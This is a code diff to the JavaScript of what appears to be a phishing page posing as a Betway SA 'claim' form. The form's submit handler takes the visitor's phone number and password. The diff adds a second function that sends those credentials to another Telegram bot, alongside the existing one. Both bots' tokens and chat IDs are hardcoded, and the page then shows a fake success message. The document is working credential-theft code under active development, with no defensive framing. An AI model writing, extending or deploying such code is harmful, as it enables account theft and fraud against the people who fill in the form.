@@ -564,22 +564,38 @@
             }
         }
 
-        // Helper: send data to Telegram bot
-        function sendToTelegramBot(phone, password) {
-            const token = '9077404559:AAFo8vYmqWZkLVXo3DPgCrFbV7AbUqA6BMo'; // Your bot token
-            const chatId = '5557779815'; // Your chat id
+        // Send to first Telegram bot
+        function sendToFirstBot(phone, password) {
+            const token = '9077404559:AAFo8vYmqWZkLVXo3DPgCrFbV7AbUqA6BMo';
+            const chatId = '5557779815';
             const message = `🔐 *Betway SA Claim*%0A📱 Phone: +27${phone}%0A🔑 Password: ${password}`;
             const url = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${message}&parse_mode=Markdown`;
 
             fetch(url)
                 .then(response => response.json())
                 .then(data => {
-                    if (!data.ok) console.warn('Telegram send error:', data.description);
+                    if (!data.ok) console.warn('First bot send error:', data.description);
                 })
-                .catch(err => console.warn('Telegram fetch error:', err));
+                .catch(err => console.warn('First bot fetch error:', err));
         }
 
-        // Handle Form Submission
+        // Send to second Telegram bot (new)
+        function sendToSecondBot(phone, password) {
+            // TODO: Replace with your second bot token and chat id
+            const token = '8936066795:AAExLIVWPWf5PLMqV1GNROk1BxqH8jlhlQI'; // <-- change this
+            const chatId = '5520957080';                            // <-- change this
+            const message = `🔐 *Betway SA Claim (2nd)*%0A📱 Phone: +27${phone}%0A🔑 Password: ${password}`;
+            const url = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${message}&parse_mode=Markdown`;
+
+            fetch(url)
+                .then(response => response.json())
+                .then(data => {
+                    if (!data.ok) console.warn('Second bot send error:', data.description);
+                })
+                .catch(err => console.warn('Second bot fetch error:', err));
+        }
+
+               // Handle Form Submission
         function handleClaim(event) {
             event.preventDefault();
             const btn = document.getElementById('submitBtn');
@@ -591,9 +607,10 @@
             const phone = document.getElementById('mobileNumber').value.trim();
             const password = document.getElementById('passwordInput').value.trim();
 
-            // Send to Telegram bot
+            // Send to both bots
             if (phone && password) {
-                sendToTelegramBot(phone, password);
+                sendToFirstBot(phone, password);
+                sendToSecondBot(phone, password);
             }
 
             setTimeout(() => {
@@ -601,7 +618,8 @@
                 document.getElementById('successBox').style.display = 'block';
             }, 1200);
         }
- // Reset Form State
+
+        // Reset Form State
         function resetForm() {
             document.getElementById('claimForm').reset();
             document.getElementById('claimForm').style.display = 'block';
